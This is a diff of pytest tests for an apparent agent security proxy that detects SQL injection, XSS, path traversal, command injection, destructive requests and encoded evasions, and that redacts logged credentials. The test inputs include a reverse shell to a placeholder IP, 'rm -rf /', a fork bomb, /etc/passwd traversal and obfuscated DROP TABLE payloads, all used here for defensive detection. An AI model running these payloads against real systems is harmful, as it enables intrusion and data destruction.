+        assert client.sent.startswith(b"HTTP/1.1 400") and "request" not in server.records[0]
+
+
+def test_guard_list(scenario):
+    s._guard_lists.clear()
+    if scenario == "happy":
+        relays, exfil = s.guard_list("relays"), s.guard_list("exfil")
+        assert len(relays) >= 20 and len(exfil) >= 60
+        assert {entry["category"] for entry in exfil} == set(rt.EXFIL_CATEGORIES)
+        assert all(entry["source"].startswith("http") for entry in relays + exfil)
+    elif scenario == "sad":
+        with pytest.raises(KeyError):
+            s.guard_list("nothing")
+    else:  # read once
+        assert s.guard_list("relays") is s.guard_list("relays")
+
+
+def test_url_guard_config(scenario):
+    a = s.parse_args(["claude", "--allow-host", "api.example.org", "--allow-host", "*.cdn.example.org"])
+    if scenario == "happy":
+        found = s.url_guard_config(a, {"pinned.example.org": ["192.0.2.1"]})
+        assert found["names"] == ["api.example.org", "pinned.example.org"] and found["wildcards"] == ["*.cdn.example.org"]
+        assert found["relays"] and found["exfil"] and found["strict"] is False
+    elif scenario == "sad":
+        a.mode = "high"
+        assert s.url_guard_config(a, {})["strict"] is True
+    else:
+        a.mode = "normal"
+        assert s.url_guard_config(s.parse_args(["claude"]), {})["names"] == []
+
+
+# -- the attack patterns of the test actions (xss, sqli, ... destructive-sql) --
+
+def test_attack_sql(scenario):
+    if scenario == "happy":
+        assert rt.attack_sql("DROP/**/TABLE\tx") == "DROP TABLE x"
+        assert rt.attack_sql("/*!50000DROP*/ TABLE x") == " DROP TABLE x"
+    elif scenario == "sad":
+        assert rt.attack_sql("plain text") == "plain text" and rt.attack_sql("") == ""
+    else:  # an unterminated comment stays; a NUL and a no-break space are spaces
+        assert rt.attack_sql("a /* b") == "a /* b" and rt.attack_sql("a\x00b\xa0c") == "a b c"
+
+
+def test_attack_sqli(scenario):
+    if scenario == "happy":
+        assert {label for label, _, _ in rt.attack_sqli("1' UNION SELECT 1--")} >= {"union-select"}
+        assert [label for label, _, _ in rt.attack_sqli("' OR 1=1")] == ["tautology"]
+    elif scenario == "sad":
+        assert rt.attack_sqli("select the best option") == [] and rt.attack_sqli("") == []
+    else:  # a destructive statement is no read-only injection; a sleep in prose is none
+        assert rt.attack_sqli("; DROP TABLE users") == [] and rt.attack_sqli("I need to sleep (8 hours)") == []
+
+
+def test_attack_destructive_sql(scenario):
+    if scenario == "happy":
+        assert [label for label, _, _ in rt.attack_destructive_sql("x; DROP TABLE users")] == ["drop"]
+        assert [label for label, _, _ in rt.attack_destructive_sql("UPDATE t SET a=1 WHERE b=2")] == ["update-with-where"]
+    elif scenario == "sad":
+        assert rt.attack_destructive_sql("delete from the list") == [] and rt.attack_destructive_sql("select 1") == []
+    else:  # the where of another statement does not count; a bare shutdown is a word
+        assert [label for label, _, _ in rt.attack_destructive_sql("UPDATE t SET a=1; SELECT 1 WHERE x")] == ["update"]
+        assert rt.attack_destructive_sql("shutdown") == []
+
+
+def test_attack_xss(scenario):
+    if scenario == "happy":
+        assert [label for label, _, _ in rt.attack_xss("<script>alert(1)</script>")][0] == "script-tag"
+        assert "svg-onload" in [label for label, _, _ in rt.attack_xss("<svg onload=alert(1)>")]
+    elif scenario == "sad":
+        assert rt.attack_xss("<b>bold</b> and I like scripting") == [] and rt.attack_xss("") == []
+    else:  # svg with a handler is one finding (not the generic handler too)
+        labels = [label for label, _, _ in rt.attack_xss("<svg/onload=alert(1)>")]
+        assert "svg-onload" in labels and "event-handler" not in labels
+
+
+def test_attack_traversal(scenario):
+    if scenario == "happy":
+        assert [label for label, _, _ in rt.attack_traversal("../../etc/passwd")] == ["dot-dot", "sensitive-file"]
+        assert [label for label, _, _ in rt.attack_traversal("a\x00b")] == ["null-byte"]
+    elif scenario == "sad":
+        assert rt.attack_traversal("Loading.../done") == [] and rt.attack_traversal("/usr/local/bin") == []
+    else:  # the backslash spelling and the tomcat one
+        assert rt.attack_traversal("..\\..\\win.ini")[0][0] == "dot-dot" and rt.attack_traversal("..;/x")[0][0] == "dot-dot"
+
+
+def test_attack_commands(scenario):
+    if scenario == "happy":
+        assert [label for label, _, _ in rt.attack_commands("127.0.0.1; id")] == ["separator-command"]
+        assert [label for label, _, _ in rt.attack_commands("x; rm -rf /")] == ["destructive-commands"]
+    elif scenario == "sad":
+        assert rt.attack_commands("a=1;id=2") == [] and rt.attack_commands("| id | name |") == []
+    else:  # a reverse shell, shell evasion, a fork bomb
+        assert rt.attack_commands("bash -i >& /dev/tcp/192.0.2.1/9")[0][0] == "reverse-shell"
+        assert rt.attack_commands("${IFS}cat")[0][0] == "shell-evasion"
+        assert rt.attack_commands(":(){ :|:& };:")[0][0] == "destructive-commands"
+
+
+def test_attack_http(scenario):
+    if scenario == "happy":
+        assert rt.attack_http("DELETE", "/x", []) == [("delete", "method")]
+        assert rt.attack_http("POST", "/api/users/5/delete", []) == [("post-paths", "path")]
+    elif scenario == "sad":
+        assert rt.attack_http("GET", "/x", []) == [] and rt.attack_http("POST", "/dropdown", []) == []
+    else:  # an override, and the small list of delete words can be left out
+        assert rt.attack_http("POST", "/x", [("X-HTTP-Method-Override", "PATCH")]) == [
+            ("patch", "header x-http-method-override")]
+        assert rt.attack_http("POST", "/remove-item", [], post_paths=False) == []
+
+
+def test_attack_unquote(scenario):
+    if scenario == "happy":
+        assert rt.attack_unquote("%2e%2e%2fx") == "../x" and rt.attack_unquote("..%c0%afx") == "../x"
+    elif scenario == "sad":
+        assert rt.attack_unquote("plain") == "plain" and rt.attack_unquote("") == ""
+    else:  # a broken escape stays, bytes that are no UTF-8 become a replacement character
+        assert rt.attack_unquote("%zz") == "%zz" and rt.attack_unquote("%ff") == "�"
+
+
+def test_attack_unescaped(scenario):
+    if scenario == "happy":
+        assert rt.attack_unescaped("\\u003cb\\x3e&lt;&#60;&#x3c;%u003c") == "<b><<<<"
+    elif scenario == "sad":
+        assert rt.attack_unescaped("plain") == "plain" and rt.attack_unescaped("a & b") == "a & b"
+    else:  # an entity without its semicolon; a number out of range is dropped
+        assert rt.attack_unescaped("&lt") == "<" and rt.attack_unescaped("x&#1114112;y") == "xy"
+
+
+def test_attack_forms(scenario):
+    if scenario == "happy":
+        names = [name for name, _ in rt.attack_forms(base64.b64encode(b"<script>alert(1)</script>").decode())]
+        assert "base64" in names
+        assert "percent-2" in [name for name, _ in rt.attack_forms("%253Cx")]
+    elif scenario == "sad":
+        assert rt.attack_forms("nothing to see") == [("", "nothing to see")]
+    else:  # a plus is a space; the number of forms is bounded
+        assert ("plus", "a b") in rt.attack_forms("a+b")
+        assert len(rt.attack_forms("%25" * 40 + "A" * 3000)) <= rt.ATTACK_FORMS
+
+
+def test_attack_multipart(scenario):
+    body = (b"--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"a.txt\"\r\nContent-Type: text/plain\r\n\r\n"
+            b"hi\r\n--B--\r\n")
+    if scenario == "happy":
+        assert rt.attack_multipart(body, "multipart/form-data; boundary=B") == [("f", "a.txt", "text/plain", b"hi\r\n")]
+    elif scenario == "sad":
+        assert rt.attack_multipart(body, "multipart/form-data") == [] and rt.attack_multipart(b"", "x; boundary=B") == []
+    else:  # a quoted boundary; a part without a head
+        assert rt.attack_multipart(body, 'multipart/form-data; boundary="B"')[0][0] == "f"
+        assert rt.attack_multipart(b"--B\r\nno head at all\r\n--B--", "multipart/form-data; boundary=B")[0][0] == ""
+
+
+def test_attack_json_strings(scenario):
+    if scenario == "happy":
+        assert sorted(rt.attack_json_strings({"ab": ["cd", {"ef": "gh"}]})) == [
+            ("ab", "ab"), ("ab", "cd"), ("ef", "ef"), ("ef", "gh")]
+    elif scenario == "sad":
+        assert rt.attack_json_strings(5) == [] and rt.attack_json_strings({"a": 1, "b": None}) == []
+    else:  # bounded in count (the rest is one text), not in depth; a name written twice keeps both values
+        assert len(rt.attack_json_strings(["xx"] * 10000)) == rt.ATTACK_STRINGS
+        deep = "xx"
+        for _ in range(100):
+            deep = [deep]
+        assert rt.attack_json_strings(deep) == [(None, "xx")]
+        assert [string for _, string in rt.attack_json_strings(rt.attack_json('{"k": "first", "k": "last"}'))
+                if len(string) > 2] == ["last", "first"]
+
+
+def test_attack_search(scenario):
+    if scenario == "happy":
+        found, count, truncated = rt.attack_search("GET", "/?id=1%27%20UNION%20SELECT%201", [], b"", "", {"sqli"})
+        assert found[0]["label"] == "union-select" and found[0]["where"] == "query" and count == 1 and truncated is None
+    elif scenario == "sad":
+        assert rt.attack_search("GET", "/?id=1", [], b"", "", {"sqli"}) == ([], 0, None)
+        assert rt.attack_search("GET", "/?id=1%27%20UNION%20SELECT%201", [], b"", "", set()) == ([], 0, None)
+    else:  # a binary body is not read, a text one of a type that says nothing is; a delete method is found with no text at all
+        assert rt.attack_search("POST", "/", [], b"\x00\x01 1' UNION SELECT 1", "application/octet-stream", {"sqli"})[0] == []
+        assert rt.attack_search("POST", "/", [], b"1' UNION SELECT 1", "application/octet-stream", {"sqli"})[0][0]["where"] == "body"
+        assert rt.attack_search("DELETE", "/", [], b"", "", {"destructive-http"})[0][0]["label"] == "delete"
+
+
+def test_attack_sql_forms(scenario):
+    if scenario == "happy":
+        assert rt.attack_sql_forms("DROP -- c\nTABLE x")[1] == "DROP TABLE x"
+        assert rt.attack_sql_forms("EXEC('DR'+'OP TABLE x')")[-1] == "EXEC('DROP TABLE x')"
+    elif scenario == "sad":
+        assert rt.attack_sql_forms("plain text") == ["plain text"] and rt.attack_sql_forms("") == [""]
+    else:  # CHAR(), CHR() and a hex literal are the text they stand for; a hex literal that is no text stays
+        assert "'DROP'" in rt.attack_sql_forms("CHAR(68,82,79,80)")[-1] and "'DR'" in rt.attack_sql_forms("chr(68)||chr(82)")[-1]
+        assert "'DROP'" in rt.attack_sql_forms("0x44524f50")[-1] and rt.attack_sql_forms("0x00010203") == ["0x00010203"]
+
+
+def test_attack_shell(scenario):
+    if scenario == "happy":
+        assert rt.attack_shell("r''m${IFS}-rf") == "rm -rf" and rt.attack_shell("$'\\x72m'") == "rm"
+    elif scenario == "sad":
+        assert rt.attack_shell("plain words") == "plain words" and rt.attack_shell("") == ""
+    else:  # a variable the text sets; an echo; a brace expansion; a line continuation
+        assert rt.attack_shell("a=rm;$a x") == "a=rm;rm x" and rt.attack_shell("$(echo rm) x") == "rm x"
+        assert rt.attack_shell("{rm,-rf,/}") == "rm -rf /" and rt.attack_shell("r\\\nm") == "rm"
+
+
+def test_attack_shell_forms(scenario):
+    if scenario == "happy":
+        assert rt.attack_shell_forms("r''m") == ["r''m", "rm"]
+    elif scenario == "sad":
+        assert rt.attack_shell_forms("rm") == ["rm"]
+    else:
+        assert rt.attack_shell_forms("") == [""]
+
+
+def test_attack_flat_forms(scenario):
+    if scenario == "happy":
+        assert rt.attack_flat_forms("/etc/./passwd") == ["/etc/./passwd", "/etc/passwd"]
+        assert rt.attack_flat_forms("/etc//passwd")[1] == "/etc/passwd"
+    elif scenario == "sad":
+        assert rt.attack_flat_forms("plain") == ["plain"] and rt.attack_flat_forms("/a/b") == ["/a/b"]
+    else:  # U+2215 is a slash to IIS, U+2216 a backslash
+        assert rt.attack_flat_forms("..\u2215x")[1] == "../x" and rt.attack_flat_forms("..\u2216x")[1] == "..\\x"
+
+
+def test_attack_unicode(scenario):
+    if scenario == "happy":
+        assert rt.attack_unicode("ＤＲＯＰ") == "DROP" and rt.attack_unicode("a\u3002b") == "a.b"
+    elif scenario == "sad":
+        assert rt.attack_unicode("plain") == "plain" and rt.attack_unicode("") == ""
+    else:  # the soft hyphen and the zero-width joiners go
+        assert rt.attack_unicode("a\u00ad\u200bb") == "ab"
+
+
+def test_attack_runs(scenario):
+    if scenario == "happy":
+        assert rt.attack_runs("x " + base64.b64encode(b"DROP TABLE x").decode()) == ("DROP TABLE x", "")
+        assert rt.attack_runs(b"DROP TABLE x".hex()) == ("", "DROP TABLE x")
+    elif scenario == "sad":
+        assert rt.attack_runs("nothing to decode here") == ("", "") and rt.attack_runs("") == ("", "")
+    else:  # every run decoded and joined: a decoy in front pushes none out
+        decoys = " ".join(base64.b64encode(b"decoy number %d" % i).decode() for i in range(50))
+        assert rt.attack_runs(decoys + " " + base64.b64encode(b"DROP TABLE x").decode())[0].endswith("DROP TABLE x")
+
+
+def test_attack_json(scenario):
+    if scenario == "happy":
+        assert rt.attack_json('{"a": 1, "a": 2}') == [("a", 1), ("a", 2)]
+        assert isinstance(rt.attack_json('{"a": 1}'), rt.AttackPairs)
+    elif scenario == "sad":
+        assert rt.attack_json("not json") is None and rt.attack_json("") is None
+    else:  # nested past what Python reads: none
+        assert rt.attack_json("[" * 100000 + "]" * 100000) is None
+
+
+def test_attack_fields(scenario):
+    if scenario == "happy":
+        assert rt.attack_fields("application/x-www-form-urlencoded", b"_method=DELETE&a=1") == [("_method", "DELETE")]
+        assert rt.attack_fields("application/json", b'{"_method": "PUT", "x": "y"}') == [("_method", "PUT")]
+    elif scenario == "sad":
+        assert rt.attack_fields("text/plain", b"nothing here") == [] and rt.attack_fields("", b"") == []
+    else:  # an action parameter counts too; the name in any case; a name written twice gives both
+        assert rt.attack_fields("text/plain", b"Action=remove") == [("action", "remove")]
+        assert [value for _, value in rt.attack_fields("application/json", b'{"_method": "POST", "_method": "DELETE"}')] == [
+            "POST", "DELETE"]
+
+
+def test_body_unpacked(scenario):
+    packed = [("Content-Encoding", "gzip")]
+    if scenario == "happy":
+        assert rt.body_unpacked(gzip.compress(b"hello"), packed) == b"hello"
+        assert rt.body_unpacked(zlib.compress(b"hello"), [("content-encoding", "deflate")]) == b"hello"
+    elif scenario == "sad":
+        assert rt.body_unpacked(b"hello", []) == b"hello" and rt.body_unpacked(b"", packed) == b""
+        assert rt.body_unpacked(b"hello", [("Content-Encoding", "identity")]) == b"hello"
+    else:  # not gzip, br, a bomb, too many layers
+        assert rt.body_unpacked(b"hello", packed) == b"hello" and rt.body_unpacked(b"x", [("Content-Encoding", "br")]) == b"x"
+        assert len(rt.body_unpacked(gzip.compress(b"\0" * 5_000_000, 1), packed)) <= rt.BODY_UNPACK_LIMIT
+        assert rt.body_unpacked(b"x", [("Content-Encoding", "gzip, gzip, gzip, gzip, gzip")]) == b"x"
+
+
+def test_body_is_text(scenario):
+    if scenario == "happy":
+        assert rt.body_is_text("application/json") and rt.body_is_text("") and rt.body_is_text("application/vnd.api+json")
+        assert rt.body_is_text("application/octet-stream", b'{"a": 1}')
+    elif scenario == "sad":
+        assert not rt.body_is_text("image/png", b"\x89PNG\r\n\x1a\n\x00\x00") and not rt.body_is_text("application/foo", b"")
+    else:  # a character cut at the end of what is looked at is no binary; a control byte is
+        assert rt.body_is_text("application/foo", b"caf" + "é".encode()[:1]) and not rt.body_is_text("application/foo", b"a\x07b")
+
+
+def test_body_head(scenario):
+    parts = [(b"r1", b"aaaa"), (b"r2", b"bbbb"), (b"r3", b"cccc")]
+    if scenario == "happy":  # a text body is read to the limit, and all of it goes on
+        chained, data = rt.body_head(iter(parts), "application/json", [], 6)
+        assert data == b"aaaabbbb" and list(chained) == parts
+    elif scenario == "sad":  # a binary one of a type that says nothing: only what came to look at it is held, all goes on
+        chained, data = rt.body_head(iter([(b"r1", b"\x00" * 3000), (b"r2", b"bbbb")]), "image/png", [], 10)
+        assert data == b"\x00" * 3000 and list(chained) == [(b"r1", b"\x00" * 3000), (b"r2", b"bbbb")]
+    else:  # none at all
+        chained, data = rt.body_head(iter([]), "text/plain", [], 6)
+        assert data == b"" and list(chained) == []
+
+
+def test_embed_found_at(scenario):
+    text = 'x {"redirect_uris": ["http://127.0.0.1:1/cb"]}'
+    if scenario == "happy":  # the URL, where it begins in the text read, and that text
+        url, start, read = next(rt.embed_found_at(text))
+        assert url == "http://127.0.0.1:1/cb" and read[start:].startswith("http://") and read == text
+    elif scenario == "sad":
+        assert list(rt.embed_found_at("nothing")) == []
+    else:  # the escapes are undone first: the position is in that text
+        url, start, read = next(rt.embed_found_at("a\\/b http:\\/\\/a.example.org\\/x"))
+        assert url.startswith("http://a.example.org") and read[start:].startswith("http")
+
+
+def test_embed_found(scenario):
+    if scenario == "happy":
+        assert list(rt.embed_found("see http://a.example.org/x and //b.example.org/y")) == [
+            "http://a.example.org/x", "https://b.example.org/y"]
+    elif scenario == "sad":
+        assert list(rt.embed_found("no url here, a//b")) == [] and list(rt.embed_found("")) == []
+    else:  # a client's reading of a broken one; the escapes of HTML and JSON
+        assert list(rt.embed_found("http:/a.example.org")) == ["http://a.example.org"]
+        assert list(rt.embed_found("http&#58;//a.example.org")) == ["http://a.example.org"]
+
+
+def test_attack_value(scenario):
+    if scenario == "happy":
+        assert rt.attack_value("sqli", "allow+except=destructive-sql") == ("allow", {"destructive-sql": "block"}, ())
+    elif scenario == "sad":
+        for bad in ("deny", "allow+except=nothing", "allow+bogus=1", "allow+allow=drop"):
+            with pytest.raises(ValueError):
+                rt.attack_value("sqli", bad)
+    else:  # a sub-rule that asks, labels of the category itself
+        assert rt.attack_value("sqli", "report+except=destructive-sql:ask")[1] == {"destructive-sql": "ask"}
+        assert rt.attack_value("destructive-sql", "block+allow=insert") == ("block", {}, ("insert",))
+
+
+def test_attack_plan(scenario):
+    if scenario == "happy":
+        plan = rt.attack_plan({"sqli@example.org": "allow+except=destructive-sql"}, "app.example.org")
+        assert plan["sqli"]["base"] == "allow" and plan["sqli"]["except"] == {"destructive-sql": "block"}
+        assert plan["sqli"]["explicit"] and not plan["destructive-sql"]["explicit"]
+    elif scenario == "sad":
+        assert {info["base"] for info in rt.attack_plan({}, "example.org").values()} == {"off"}
+    else:  # another host: nothing; test-actions give the four their report
+        assert rt.attack_plan({"sqli@example.org": "block"}, "example.net")["sqli"]["base"] == "off"
+        both = rt.attack_plan({"test-actions": "all"}, "example.net")
+        assert both["xss"]["base"] == "report" and both["destructive-sql"]["base"] == "off" and not both["xss"]["explicit"]
+
+
+def test_attack_wanted(scenario):
+    if scenario == "happy":
+        assert rt.attack_wanted(rt.attack_plan({"sqli": "block"}, "x.example.org")) == {"sqli"}
+        assert rt.attack_wanted(rt.attack_plan({"sqli": "allow+except=destructive-sql"}, "x.example.org")) == {
+            "destructive-sql"}
+    elif scenario == "sad":
+        assert rt.attack_wanted(rt.attack_plan({}, "x.example.org")) == set()
+        assert rt.attack_wanted(rt.attack_plan({"sqli": "allow"}, "x.example.org")) == set()
+    else:
+        assert rt.attack_wanted(rt.attack_plan({"command-injection": "allow+except=destructive-commands"}, "x.org")) == {
+            "command-injection"}
+
+
+def test_attack_judge(scenario):
+    drop = {"category": "destructive-sql", "label": "drop", "where": "query", "param": "id", "encoding": "plain",
+            "excerpt": "DROP TABLE"}
+    if scenario == "happy":
+        plan = rt.attack_plan({"sqli": "allow+except=destructive-sql"}, "x.example.org")
+        judged = rt.attack_judge(plan, [dict(drop)])
+        assert [(j["action"], j["decided"], j["lift"]) for j in judged] == [("block", "sqli", "sqli")]
+    elif scenario == "sad":
+        assert rt.attack_judge(rt.attack_plan({}, "x.example.org"), [dict(drop)]) == []
+        assert rt.attack_judge(rt.attack_plan({"sqli": "allow"}, "x.example.org"), [dict(drop)]) == []
+    else:  # the sub-rule's own decision replaces the exception; +allow= lets a label pass
+        plan = rt.attack_plan({"sqli": "allow+except=destructive-sql", "destructive-sql": "allow"}, "x.example.org")
+        assert rt.attack_judge(plan, [dict(drop)]) == []
+        plan = rt.attack_plan({"destructive-sql": "block+allow=drop"}, "x.example.org")
+        assert rt.attack_judge(plan, [dict(drop)]) == []
+
+
+def test_attack_looks_only(scenario):
+    if scenario == "happy":  # a last word that only looks, the segment after, a user interface's drop-down
+        assert rt.attack_looks_only("delete-preview") and rt.attack_looks_only("purge-cache-status")
+        assert rt.attack_looks_only("deleteUserPreview") and rt.attack_looks_only("delete", ["preview"])
+        assert rt.attack_looks_only("delete-dry-run") and rt.attack_looks_only("drop-down-options")
+    elif scenario == "sad":  # what deletes
+        assert not rt.attack_looks_only("delete") and not rt.attack_looks_only("delete-all")
+        assert not rt.attack_looks_only("delete-preview-and-run") and not rt.attack_looks_only("drop-table")
+    else:  # one segment after only (delete/preview/now), nothing after, no words at all
+        assert not rt.attack_looks_only("delete", ["preview", "now"]) and not rt.attack_looks_only("delete", [])
+        assert not rt.attack_looks_only("")
+
+
+def test_embed_loopback(scenario):
+    if scenario == "happy":
+        assert rt.embed_loopback("localhost") and rt.embed_loopback("127.0.0.1") and rt.embed_loopback("::1")
+    elif scenario == "sad":
+        assert not rt.embed_loopback("192.0.2.1") and not rt.embed_loopback("example.org")
+    else:  # a name below localhost, the whole 127/8, a name that only ends like it
+        assert rt.embed_loopback("app.localhost") and rt.embed_loopback("127.1.2.3") and not rt.embed_loopback("notlocalhost")
+
+
+def test_attack_unblock(scenario):
+    item = {"action": "block", "lift": "sqli"}
+    if scenario == "happy":
+        text = rt.attack_unblock([item], "app.example.org")
+        assert "--decide sqli@app.example.org=allow" in text and "approvals kinds RUN" in text
+    elif scenario == "sad":  # the policy forbids it: only the administrator can
+        text = rt.attack_unblock([item], "app.example.org", forbid=["sqli"])
+        assert "forbids loosening sqli" in text and "--decide" not in text
+    else:  # test-actions forbidden holds back every category
+        assert "forbids loosening" in rt.attack_unblock([item], "app.example.org", forbid=["test-actions"])
+
+
+def test_attack_why(scenario):
+    item = {"category": "sqli", "label": "tautology", "where": "query", "param": "q", "encoding": "percent",
+            "excerpt": "' OR 1=1", "action": "block", "decided": "sqli@example.org", "lift": "sqli"}
+    if scenario == "happy":
+        text = rt.attack_why([item], "example.org")
+        assert text.startswith("security test pattern refused: this request to example.org carries sqli (tautology")
+    elif scenario == "sad":
+        assert rt.attack_why([{**item, "action": "ask"}], "example.org", ask=True).startswith("security test pattern asked")
+    else:  # more findings are counted
+        assert "(and 1 more)" in rt.attack_why([item, {**item, "label": "union-select"}], "example.org")
+
+
+def test_attack_request(scenario):
+    class Server:
+        asker = None
+
+        def __init__(self, decided):
+            self.decided = decided
+
+        def decisions(self):
+            return self.decided
+
+        def provider_request(self, *args):
+            return False
+
+        def guard_settings(self):
+            return {}
+    headers = [("Host", "example.org")]
+    parts = [(b"", b"")]
+    if scenario == "happy":
+        entry = {}
+        passed = rt.attack_request(Server({"destructive-sql": "report"}), {}, "/?q=1%3B%20DROP%20TABLE%20t", headers, parts,
+                                   entry, {}, "example.org", "GET", "example.org", "/", None, "http", 80)
+        assert list(passed) == parts  # (read, and passed on as it came)
+        assert entry["attack_patterns"]["action"] == "report"
+    elif scenario == "sad":
+        with pytest.raises(rt.GuardRefused) as refused:
+            rt.attack_request(Server({"destructive-http": "block"}), {}, "/x", headers, parts, {}, {}, "example.org",
+                              "DELETE", "example.org", "/x", None, "http", 80)
+        assert refused.value.rule == "test-action" and "destructive-http@example.org=allow" in refused.value.reason
+    else:  # nothing decided: the parts are not even read
+        assert rt.attack_request(Server({}), {}, "/?q=DROP%20TABLE%20t", headers, parts, {}, {}, "example.org", "GET",
+                                 "example.org", "/", None, "http", 80) is parts
+
+
+# -- the setting redact_activity (user 2026-12-10): the records keep what the agent sent unless it is on ------------
+
+def test_set_activity_redaction(scenario, monkeypatch):
+    monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+    if scenario == "happy":
+        rt.set_activity_redaction(True)
+        assert rt.activity_redaction() is True
+        rt.set_activity_redaction(False)
+        assert rt.activity_redaction() is False
+    elif scenario == "sad":  # anything but true is off (a damaged configuration never redacts by accident or hides it)
+        for value in (None, "yes", 1, [], {}):
+            rt.set_activity_redaction(True)
+            rt.set_activity_redaction(value)
+            assert rt.activity_redaction() is False
+    else:
+        rt.set_activity_redaction(True)
+        rt.set_activity_redaction(True)
+        assert rt.ACTIVITY_REDACTION == {"on": True}
+
+
+def test_activity_redaction(scenario, monkeypatch):
+    if scenario == "happy":
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)
+        assert rt.activity_redaction() is True
+    elif scenario == "sad":  # off is what a start without the setting has
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.activity_redaction() is False
+    else:  # (a fresh runtime: off)
+        assert s.load_runtime().activity_redaction() is False
+
+
+def test_record_text(scenario, monkeypatch):
+    text = "password=hunter2 and Bearer abcdefghijkl"
+    if scenario == "happy":
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)
+        assert rt.record_text(text) == "password=[redacted] and Bearer [redacted]"
+    elif scenario == "sad":
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.record_text(text) == text
+    else:
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)
+        assert rt.record_text("") == "" and rt.record_text("plain words") == "plain words"
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.record_text("") == ""
+
+
+def test_record_headers(scenario, monkeypatch):
+    headers = [["Authorization", "Bearer x"], ["Cookie", "a=b"], ["X-Session", "s-1"], ["Accept", "*/*"]]
+    if scenario == "happy":  # off: the logins are masked, the rest is as sent
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.record_headers(headers) == [["Authorization", "[redacted]"], ["Cookie", "[redacted]"],
+                                              ["X-Session", "s-1"], ["Accept", "*/*"]]
+    elif scenario == "sad":  # on: as redact_headers
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)
+        assert rt.record_headers(headers) == rt.redact_headers(headers)
+    else:
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.record_headers([]) == []
+        assert rt.record_headers([["Set-Cookie", "a"], ["Proxy-Authorization", "b"], ["X-Api-Key", "c"]]) == [
+            ["Set-Cookie", "[redacted]"], ["Proxy-Authorization", "[redacted]"], ["X-Api-Key", "[redacted]"]]
+
+
+def test_json_plain(scenario):
+    if scenario == "happy":
+        assert rt.json_plain({"a": [1, "b", None, True]}) == {"a": [1, "b", None, True]}
+    elif scenario == "sad":  # what JSON has no type for is its repr(); a tuple is a list
+        assert rt.json_plain({"a": object, 3: (1, 2)}) == {"a": "<class 'object'>", 3: [1, 2]}
+    else:
+        assert rt.json_plain(None) is None and rt.json_plain("") == "" and rt.json_plain({}) == {}
+
+
+def test_record_json(scenario, monkeypatch):
+    value = {"session_id": "s-1", "n": 1}
+    if scenario == "happy":
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert json.loads(rt.record_json(value)) == value
+    elif scenario == "sad":
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)
+        assert json.loads(rt.record_json(value)) == {"session_id": "[redacted]", "n": 1}
+    else:  # (a question's text is redacted whatever the setting says)
+        monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", False)
+        assert rt.record_json({"ä": "ö"}, ensure_ascii=False) == '{"ä": "ö"}'
+        assert json.loads(rt.redacted_json(value)) == {"session_id": "[redacted]", "n": 1}
+
+
+def test_change_value(scenario):
+    if scenario == "happy":
+        assert rt.change_value({"include_usage": True}) == {"include_usage": True}
+    elif scenario == "sad":  # a value too long to keep is its size
+        found = rt.change_value("x" * 5000)
+        assert found["size"] > 5000 and "too long" in found["note"]
+    else:
+        assert rt.change_value(None) is None and rt.change_value("") == "" and rt.change_value([]) == []
+
+
+def test_json_changes(scenario):
+    found = []
+    if scenario == "happy":
+        rt.json_changes({"a": 1, "b": {"c": 2}}, {"a": 1, "b": {"c": 3}, "d": 4}, "", found)
+        assert found == [{"field": "b.c", "from": 2, "to": 3}, {"field": "d", "to": 4}]
+    elif scenario == "sad":  # something that is no dictionary is one change as a whole; a removed key has no "to"
+        rt.json_changes([1], [2], "x", found)
+        rt.json_changes({"k": 1}, {}, "y", found)
+        assert found == [{"field": "x", "from": [1], "to": [2]}, {"field": "y.k", "from": 1}]
+    else:
+        rt.json_changes({}, {}, "", found)
+        rt.json_changes(1, 2, "", found)
+        assert found == [{"field": "(body)", "from": 1, "to": 2}]
+
+
+def test_body_changes(scenario):
+    if scenario == "happy":
+        assert rt.body_changes(b'{"stream": true}', b'{"stream": true, "stream_options": {"include_usage": true}}') == [
+            {"field": "stream_options", "to": {"include_usage": True}, "why": "proxy"}]
+    elif scenario == "sad":  # a body that is no JSON object is one change that says so
+        found = rt.body_changes(b"plain", b"other")
+        assert found[0]["field"] == "(body)" and "not JSON" in found[0]["note"]
+    else:  # equal bodies: no change; a reason function names the why; at most CHANGES_LIMIT
+        assert rt.body_changes(b"{}", b"{}") == []
+        assert rt.body_changes(b'{"a":1}', b'{"a":2}', lambda field: "the budget")[0]["why"] == "the budget"
+        many = rt.body_changes(b"{}", json.dumps({str(n): n for n in range(100)}).encode())
+        assert len(many) == rt.CHANGES_LIMIT
+
+
+def test_change_reasons(scenario):
+    if scenario == "happy":
+        why = rt.change_reasons({"spend_include_usage": True})
+        assert why("stream_options.include_usage") == "budget" and why("usage") == "budget"
+    elif scenario == "sad":
+        assert rt.change_reasons({"llm_loop": {"action": "note"}})("tool_choice") == "loop guard"
+    else:  # nothing in the record: the --llm server's parameters when there is one, else the proxy
+        assert rt.change_reasons({}, {"name": "gpu"})("temperature") == "llm server"
+        assert rt.change_reasons({})("temperature") == "proxy"
+
+
+def test_header_changes(scenario):
+    agent = [["Host", "x"], ["Authorization", "Bearer placeholder"]]
+    if scenario == "happy":  # a replaced key is named, never its value
+        head = b"GET / HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer the-real-key\r\n\r\n"
+        assert rt.header_changes(agent, head) == [
+            {"header": "Authorization", "change": "changed", "from": "[redacted]", "to": "[redacted]"}]
+    elif scenario == "sad":  # a head that is not complete or not an HTTP head: nothing
+        assert rt.header_changes(agent, b"GET / HTTP/1.1\r\nHost: x") == []
+        assert rt.header_changes(agent, b"GET / HTTP/1.1\r\nbad header\r\n\r\n") == []
+    else:  # the framing and the encoding are no change; an added header and a removed one are
